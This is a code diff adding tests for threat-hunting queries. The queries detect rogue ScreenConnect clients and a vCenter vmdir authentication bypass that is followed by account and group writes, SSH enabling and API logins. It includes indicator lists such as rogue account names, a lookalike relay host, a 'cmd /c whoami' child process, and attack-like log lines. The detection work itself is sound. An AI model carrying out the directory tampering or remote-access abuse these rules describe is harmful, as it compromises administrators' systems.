+    assert rogue_sc([_rogue_sc_setup("pc1"), _rogue_sc_start("pc1", ours), _rogue_sc_child("pc1", "cmd.exe", "cmd /c whoami")]) == {}
+    assert rogue_sc([_rogue_sc_start("pc1", inst="0000000000000000"), _rogue_sc_setup("pc1")]) == {}
+    # a second, unknown client on a managed host still shows
+    got = rogue_sc([_rogue_sc_start("pc1", ours), _rogue_sc_setup("pc1"), _rogue_sc_start("pc1")])
+    assert got == {ROGUE_SC_RELAY: ("1-high", "Rogue ScreenConnect Client", 1)}, got
+    assert rogue_sc([_rogue_sc_start("pc1", "xsupport-relay.corp.example.evil.test"), _rogue_sc_setup("pc1")])  # anchored
+    # emptied allowlists approve nothing, even when the client has no instance folder
+    empty = src.replace(r"support-relay\.corp\.example", "").replace("0000000000000000", "")
+    renamed = dict(_rogue_sc_start("pc1"), ImageFileName=r"\Device\HarddiskVolume3\ProgramData\svc.exe")
+    assert rogue_sc([_rogue_sc_setup("pc1"), renamed], empty)[ROGUE_SC_RELAY][0] == "1-high"
+
+
+def test_rogue_screenconnect_cql_lines_stay_short():
+    assert all(len(l) < 250 for l in _read(ROGUE_SC_CQL).splitlines() if "=/" in l)
+
+
+# ---------- VMware vCenter vmdir auth bypass CVE-2026-123903 / CVE-2026-123890 (vmdird syslog, access logs, firewall, SPL) ----------
+VCVM_SPL = "spl/initial-access/vcenter-vmdir-auth-bypass.spl"
+VCVM_DC = "dc=vsphere,dc=local"
+VCVM_ADMIN = f"cn=Administrator,cn=Users,{VCVM_DC}"
+VCVM_GROUP = f"cn=Administrators,cn=Builtin,{VCVM_DC}"
+
+
+def vcvm_spl(events, rows_out=None):
+    """Emulate the vCenter hunt. events: dicts with t, host, _raw (and any extracted fields). Returns one finding label or None per event."""
+    spl = _read(VCVM_SPL)
+    assert spl, "vCenter SPL hunt missing"
+    _pin(spl, '| eval client=replace(coalesce(bind_ip, write_ip, src_ip, src, clientip, web_ip), "(?i)^::ffff:", "")',
+         "| eval method=upper(coalesce(req_method, http_method, method)), uri=coalesce(req_uri, uri_path, uri, url), ua=coalesce(http_user_agent, useragent, user_agent, _raw)",
+         r'| eval dn=replace(dn, "\s*([,=])\s*", "\1")',
+         r'| eval names=replace(coalesce(dn, bind_dn, "") . " " . coalesce(actor, ""), "\s*([,=])\s*", "\1")',
+         "| eval fail_t=if(sig_fail=1, _time, null())",
+         "| sort 0 _time, - sig_fail",
+         "| foreach write_ip actor bind_dn [eval <<FIELD>>=nullif('<<FIELD>>', \"\")]",
+         "| streamstats max(fail_t) AS last_fail BY host, client")
+    pre, post = spl.split("| streamstats", 1)
+    rexes = [py(x).replace("(?<", "(?P<") for x in re.findall(r'^\| rex "(.*)"\s*$', spl, re.M)]
+    assert len(rexes) == 5, rexes
+    assert pre.index("| eval dn=replace(") < pre.index("| eval names=")
+    denied = re.search(r"dest_port=2012 [^\n]* NOT action IN \(([^)]*)\)\)", pre)
+    denied = re.findall(r'"([^"]+)"', denied.group(1)) if denied else []
+    keep = re.search(r"^\| where (sig_.*)$", pre, re.M).group(1).replace("=1", "").split(" OR ")
+    labels = [(re.findall(r"(\w+)=1", c), lab) for c, lab in re.findall(r'^\s+(sig_[^",]*), "([^"]+)"', post, re.M)]
+    assert labels
+    first = lambda r, *names: next((r[n] for n in names if r.get(n) is not None), None)  # noqa: E731
+    rows = []
+    for i, e in enumerate(events):
+        r = dict(e, _time=e["t"], idx=i)
+        for x in rexes:
+            g = re.search(x, e["_raw"])
+            r.update({k: int(v) if v.isdigit() else v for k, v in (g.groupdict() if g else {}).items() if v})  # an empty capture is no field
+        if r.get("dest_port") == 2012 and str(r.get("action")).lower() in denied:
+            continue  # dropped by the base search
+        if r.get("dn"):
+            r["dn"] = re.sub(r"\s*([,=])\s*", r"\1", r["dn"])
+        r["client"] = first(r, "bind_ip", "write_ip", "src_ip", "src", "clientip", "web_ip")
+        if r["client"]:
+            r["client"] = re.sub("(?i)^::ffff:", "", r["client"])
+        r["method"] = (first(r, "req_method", "http_method", "method") or "").upper() or None
+        r["uri"] = first(r, "req_uri", "uri_path", "uri", "url")
+        r["ua"] = first(r, "http_user_agent", "useragent", "user_agent", "_raw")
+        r["names"] = re.sub(r"\s*([,=])\s*", r"\1", (first(r, "dn", "bind_dn") or "") + " " + (r.get("actor") or ""))
+        r = {k: v for k, v in r.items() if v is not None}
+        _spl_eval_flags(pre, r)
+        if any(r.get(s.strip()) for s in keep):
+            rows.append(r)
+    rows.sort(key=lambda r: (r["_time"], -r["sig_fail"]))
+    last = {}
+    for r in rows:
+        if r.get("client"):  # streamstats skips rows with a null BY field
+            k = (r["host"], r["client"])
+            if r["sig_fail"]:
+                last[k] = r["_time"]
+            if k in last:
+                r["last_fail"] = last[k]
+        _spl_eval_flags(post, r)
+    out = [None] * len(events)
+    for r in rows:
+        out[r["idx"]] = next((lab for sigs, lab in labels if all(r.get(s) for s in sigs)), None)
+    if rows_out is not None:
+        rows_out.extend(rows)
+    return out
+
+
+def _vcvm_ev(raw, t=0, host="vc01", **fields):
+    return dict(_raw=raw, t=t, host=host, **fields)
+
+
+def _vcvm_bind(ip, t=0, dn=VCVM_ADMIN, err=49, method="SASL", **kw):
+    return _vcvm_ev(f'vmdird  t@140: Bind Request Failed ({ip}) error {err}: Protocol version: 3, Bind DN: "{dn}", Method: {method}', t, **kw)
+
+
+def _vcvm_write(ip, dn, t=1, op="Modify", by=VCVM_ADMIN, via="Ext", **kw):
+    return _vcvm_ev(f"vmdird  t@140: {op} Entry ({dn})(from {ip})(by {by})(via {via})(USN 5012,0) (conv Time: 0)", t, **kw)
+
+
+def _vcvm_http(method, uri, ua="Mozilla/5.0", ip="10.9.9.9", **kw):
+    return _vcvm_ev(f'{ip} vc01:5480 - [16/Dec/2026:13:38:01 +0000] "{method} {uri} HTTP/1.1" 200 12 "-" "{ua}"', **kw)
+
+
+def test_vcenter_vmdir_failed_bind_then_write():
+    ip, other = "203.0.113.7", f"cn=foo,cn=Services,{VCVM_DC}"
+    for ev in ([_vcvm_bind(ip), _vcvm_write(ip, f"cn=helper,cn=Users,{VCVM_DC}", op="Add")],
+               [_vcvm_bind(ip), _vcvm_write(ip, VCVM_GROUP)],
+               [_vcvm_bind(ip), _vcvm_write(ip, other, op="Delete", t=300)],
+               [_vcvm_bind(ip, dn=""), _vcvm_write(ip, other)],  # Bind DN is empty when the account did not resolve
+               [_vcvm_bind(ip), _vcvm_write(ip, f"cn=ACME (EMEA),cn=x,{VCVM_DC}")],  # parentheses inside a DN
+               [_vcvm_bind("::ffff:" + ip), _vcvm_write(ip, other)],
+               [_vcvm_bind(ip, t=0), _vcvm_bind(ip, t=9000), _vcvm_write(ip, other, t=9001)]):  # an old failure does not hide a new pair
+        got = vcvm_spl(ev)
+        assert got[0] is None and got[-1].startswith("1 Failed SASL bind"), (ev, got)
+    rev = vcvm_spl([_vcvm_write(ip, other, t=5), _vcvm_bind(ip, t=5)])  # same second, newest event first
+    assert rev[0].startswith("1 Failed SASL bind"), rev
+
+
+def test_vcenter_vmdir_failed_bind_benign():
+    ip, other = "10.1.1.50", f"cn=foo,cn=Services,{VCVM_DC}"
+    for ev in ([_vcvm_bind(ip)],  # one wrong password
+               [_vcvm_bind(ip), _vcvm_bind(ip, t=5), _vcvm_bind(ip, t=9)],
+               [_vcvm_bind(ip), _vcvm_write(ip, other, t=301, by="administrator@vsphere.local")],
+               [_vcvm_bind(ip), _vcvm_write(ip, other, t=86401)],
+               [_vcvm_write(ip, VCVM_ADMIN)],  # a simple-bind tool with no failed SASL bind before it
+               [_vcvm_write(ip, other, t=0), _vcvm_bind(ip, t=1)],
+               [_vcvm_bind(ip), _vcvm_write("10.1.1.51", other)],
+               [_vcvm_bind(ip), _vcvm_write(ip, other, host="vc02")],
+               [_vcvm_bind(ip, method="Simple"), _vcvm_write(ip, other)],  # a failed simple bind clears the token
+               [_vcvm_bind(ip, err=53), _vcvm_write(ip, other)],
+               [_vcvm_bind(ip), _vcvm_write("", VCVM_ADMIN, by="", via="Int")],  # vmdir's own bad-password counter update
+               [_vcvm_bind(ip), _vcvm_write("", f"cn=jdoe,cn=Users,{VCVM_DC}", op="Add", by="", via="Rep")],
+               [_vcvm_write("", VCVM_GROUP, by="", via="Rep")],
+               [_vcvm_bind("127.0.0.1"), _vcvm_write("127.0.0.1", f"cn=jdoe,cn=Users,{VCVM_DC}", op="Add", by="administrator@vsphere.local")]):
+        assert not any(vcvm_spl(ev)), (ev, vcvm_spl(ev))
+    # mistyped password, then a completed SASL bind: the writer is logged as a UPN, so it ranks low
+    got = vcvm_spl([_vcvm_bind(ip), _vcvm_write(ip, other, by="administrator@vsphere.local")])[1]
+    assert got.startswith("4 "), got
+    # the same admin adding a user from a non-vCenter host is still an account change worth a look, but not priority 1
+    got = vcvm_spl([_vcvm_bind(ip), _vcvm_write(ip, f"cn=jdoe,cn=Users,{VCVM_DC}", op="Add", by="administrator@vsphere.local")])[1]
+    assert got.startswith("2 "), got
+
+
+def test_vcenter_vmdir_held_connection():
+    # the leftover session lasts as long as the connection: password reset at 20 minutes, clean-up at 28 minutes
+    ip = "203.0.113.9"
+    got = vcvm_spl([_vcvm_bind(ip), _vcvm_write(ip, VCVM_ADMIN, t=1200), _vcvm_write(ip, f"cn=helper,cn=Users,{VCVM_DC}", op="Delete", t=1700)])
+    assert got[0] is None and all(g and g.startswith("3 Directory write under a bind DN") for g in got[1:]), got
+    # a directory name with "@" inside is still a bind DN, not a completed SASL login
+    by = f"cn=helper@vsphere.local,cn=users,{VCVM_DC}"
+    got = vcvm_spl([_vcvm_bind(ip), _vcvm_write(ip, f"cn=foo,cn=Services,{VCVM_DC}", by=by, t=1), _vcvm_write(ip, f"cn=foo,cn=Services,{VCVM_DC}", by=by, t=1200)])
+    assert got[1].startswith("1 Failed SASL") and (got[2] or "").startswith("3 Directory write under a bind DN"), got
+
+
+def test_vcenter_vmdir_account_and_group_writes():
+    new = f"cn=helper,cn=Users,{VCVM_DC}"
+    assert vcvm_spl([_vcvm_write("10.1.1.50", new, op="Add")])[0].startswith("2 ")
+    assert vcvm_spl([_vcvm_write("10.1.1.50", VCVM_GROUP, by="administrator@vsphere.local")])[0].startswith("2 ")
+    for node in ("192.0.2.20", "127.0.0.1", "::1"):
+        assert vcvm_spl([_vcvm_write(node, new, op="Add")])[0] is None, node  # allowlisted node
+    # the logged DN keeps the client's own spacing and escapes
+    for dn in ("cn=helper, cn=Users, dc=vsphere, dc=local", "cn = helper , cn = Users , dc=vsphere,dc=local", f"cn=Svc\\, Backup,cn=Users,{VCVM_DC}"):
+        assert (vcvm_spl([_vcvm_write("10.1.1.50", dn, op="Add")])[0] or "").startswith("2 "), dn
+    assert vcvm_spl([_vcvm_write("10.1.1.50", f"cn=x,cn=Services,cn=Users,{VCVM_DC}", op="Add")])[0] is None  # not directly under cn=Users
+    assert vcvm_spl([_vcvm_write("10.1.1.50", new)])[0] is None  # an edit of an ordinary user
+    assert vcvm_spl([_vcvm_write("10.1.1.50", f"cn=Users,cn=Builtin,{VCVM_DC}")])[0] is None
+    # an account made over the RPC interface has no client address (CVE-2026-123890)
+    rpc = vcvm_spl([_vcvm_write("", f"cn=helper@vsphere.local,cn=users,{VCVM_DC}", op="Add", by="", via="Int")])[0]
+    assert rpc.startswith("3 Account added") and "no client" in rpc, rpc
+
+
+def test_vcenter_vmdir_rogue_names():
+    for n in ("Service Monitor", "svcmon", "svc-vpx", "svc-vpx13", "svc-vpxb", "VW Admin", "vwadmin", "vwsrp2", "sps-ab12", "sps-a-b", "svcmon@vsphere.local"):
+        got = vcvm_spl([_vcvm_write("127.0.0.1", f"cn={n},cn=Users,{VCVM_DC}", op="Add")])[0]
+        assert got and got.startswith("1 Known rogue"), n
+    assert (vcvm_spl([_vcvm_write("127.0.0.1", "cn=svcmon, cn=Users, dc=vsphere, dc=local", op="Add")])[0] or "").startswith("1 Known rogue")
+    spaced = "cn=svcmon, cn=Users, dc=vsphere, dc=local"  # same spacing in the bind DN and the "by" field
+    for ev in (_vcvm_bind("127.0.0.1", dn=spaced, method="Simple"), _vcvm_write("127.0.0.1", f"cn=x,{VCVM_DC}", by=spaced)):
+        assert (vcvm_spl([ev])[0] or "").startswith("1 Known rogue"), ev
+    assert vcvm_spl([_vcvm_write("127.0.0.1", f"cn=x,{VCVM_DC}", by="svcmon@vsphere.local")])[0].startswith("1 Known rogue")
+    assert vcvm_spl([_vcvm_bind("127.0.0.1", dn=f"cn=vwadmin,cn=Users,{VCVM_DC}", method="Simple")])[0].startswith("1 Known rogue")
+    for dn in (f"cn=svc-vpn,cn=Users,{VCVM_DC}", f"cn=sps-ab12,cn=ServicePrincipals,{VCVM_DC}", f"cn=mysvcmon,cn=Users,{VCVM_DC}"):
+        assert vcvm_spl([_vcvm_write("127.0.0.1", dn, op="Add")])[0] is None, dn
+
+
+def test_vcenter_vmdir_web_requests():
+    ssh = "/rest/appliance/access/ssh"
+    assert vcvm_spl([_vcvm_http("PUT", ssh)])[0].startswith("3 SSH")
+    assert vcvm_spl([_vcvm_http("PUT", "/api/appliance/access/ssh")])[0].startswith("3 SSH")
+    assert vcvm_spl([_vcvm_ev("{}", http_method="put", uri_path=ssh, src="10.9.9.9")])[0].startswith("3 SSH")
+    assert vcvm_spl([_vcvm_http("GET", ssh)])[0] is None
+    assert vcvm_spl([_vcvm_http("PUT", "/rest/appliance/access/shell")])[0] is None
+    for uri in ("/api/session", "/rest/com/vmware/cis/session", "/sdk", "/sdk/"):
+        assert vcvm_spl([_vcvm_http("POST", uri, "vcadmin")])[0].startswith("2 "), uri
+        assert vcvm_spl([_vcvm_http("POST", uri, "Python-urllib/3.10")])[0].startswith("4 "), uri
+        for ua in ("Veeam Backup & Replication", "VMware VI Client/4.0.0", "Python-urllib/3.11", "vcadmin-portal/2.1"):
+            assert vcvm_spl([_vcvm_http("POST", uri, ua)])[0] is None, (uri, ua)
+    assert vcvm_spl([_vcvm_ev("{}", http_method="POST", uri_path="/api/session", http_user_agent="vcadmin")])[0].startswith("2 ")
+    assert vcvm_spl([_vcvm_http("GET", "/ui/login", "vcadmin")])[0] is None
+    assert vcvm_spl([_vcvm_http("GET", "/api/sessions", "vcadmin")])[0] is None
+
+
+def test_vcenter_vmdir_envoy_and_client():
+    ip = "203.0.113.9"
+    head = "<14>1 2026-12-17T08:19:31Z 192.0.2.20 envoy 2342 - - info envoy[2342] [Originator@6876 sub=Default] 2026-12-17T08:19:31.070Z "
+    tail = f' via_upstream - 0 34 - 5 4 0 {ip}:51234 HTTP/1.1 TLSv1.2 192.0.2.20:443 127.0.0.1:37548 HTTP/2 - 127.0.0.1:8085 - '
+    std = '%s - - [17/Dec/2026:08:19:31 +0000] "POST /api/session HTTP/1.1" 201 34 "-" "vcadmin"'
+    for raw, want in ((head + "POST /api/session HTTP/1.1 201" + tail + '"vcadmin"', "2 API login"),
+                      (head + "POST /sdk 200" + tail + '"vcadmin"', "2 API login"),  # newer layout: protocol after the client
+                      (head + "PUT /rest/appliance/access/ssh HTTP/1.1 204" + tail + "-", "3 SSH"),
+                      ("<14>1 2026-12-17T08:19:31Z 192.0.2.20 vapi - - - " + std % ip, "2 API login"),
+                      ("192.0.2.20 " + std % ip, "2 API login"),
+                      (std % ip + ' "9.9.9.9 - - [1"', "2 API login")):  # quoted text from the client is not an address
+        rows = []
+        got = vcvm_spl([_vcvm_ev(raw)], rows)[0]
+        assert got and got.startswith(want) and rows[0]["client"] == ip, (raw, got, rows)
+    rows = []  # client logged as a host name: no address is better than the syslog sender's
+    vcvm_spl([_vcvm_ev("192.0.2.20 vapi - - - " + std % "admin-pc")], rows)
+    assert "client" not in rows[0], rows
+    for raw in (head + "POST /sdk 200" + tail + '"QueryPerf"', head + "GET /rest/appliance/access/ssh HTTP/1.1 200" + tail + "-"):
+        assert vcvm_spl([_vcvm_ev(raw)])[0] is None, raw
+
+
+def test_vcenter_vmdir_rpc_port():
+    fw = dict(_raw="allow tcp", t=0, host="fw01", dest_ip="192.0.2.20", dest_port=2012)
+    assert vcvm_spl([dict(fw, src_ip="10.9.9.9")])[0].startswith("2 TCP 2012")
+    assert vcvm_spl([dict(fw, src_ip="10.9.9.9", action="allowed")])[0].startswith("2 TCP 2012")
+    assert vcvm_spl([dict(fw, src_ip="192.0.2.20")])[0] is None
+    assert vcvm_spl([dict(fw, src_ip="10.0.0.50", action="blocked")])[0] is None  # a denied connection cannot reach the bug
+
+
+def test_vcenter_vmdir_structure():
+    spl = _read(VCVM_SPL)
+    assert spl, "vCenter SPL hunt missing"
+    assert spl.index("| where sig_") < spl.index("| sort 0") < spl.index("| streamstats") < spl.index("| fillnull")
+    assert "sourcetype=" not in spl
+    _pin(spl, '(index=vcenter ("Bind Request Failed" OR "Add Entry" OR "Modify Entry" OR "Delete Entry" OR "appliance/access/ssh" OR vcadmin OR "Python-urllib/3.10"))'
+              '\nOR (index=firewall dest_port=2012 dest_ip IN ("192.0.2.20") NOT action IN (',
+         '| eval detail=coalesce(op . " " . dn . " by " . coalesce(actor, "-") . " via " . via, method . " " . uri . " " . substr(ua, 1, 300), "failed bind as " . bind_dn, "TCP 2012 to " . dest_ip)',
+         "    max(last_fail) AS last_failed_bind,\n    values(detail) AS details\n    BY host, client, finding\n",
+         "| sort finding, - events")
 
 
 if __name__ == "__main__":
